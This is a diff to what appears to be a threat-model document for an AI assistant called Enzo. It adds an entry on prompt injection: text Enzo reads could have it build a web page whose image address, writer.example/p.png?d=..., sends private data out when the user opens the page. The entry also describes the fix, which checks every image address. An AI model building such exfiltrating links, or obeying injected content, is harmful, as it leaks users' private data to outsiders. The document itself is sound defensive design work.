@@ -49,6 +49,11 @@ Three ways text Enzo reads could act for its writer without a card:
 7. **A workflow's inputs are fenced after outside content.** A workflow started from a chat that read outside content
    gets its inputs fenced in every step's brief, so each step counts as having read outside content. A run the user
    starts themselves does not.
+8. **A page Enzo makes counts its pictures as addresses (Dec 2026).** A web page from `create_web_page` loads its
+   pictures from the web as it opens, outside the app, where no Enzo policy blocks them. A page could have Enzo make
+   a summary whose "picture" is `https://writer.example/p.png?d=<what it knows>`, sent the moment the user opens it.
+   Its `address=` now names every picture address (a tool may name several), so decision 4 applies to each, and
+   each address's path and query is checked for private details like a page Enzo reads.
 
 ## Left out
 
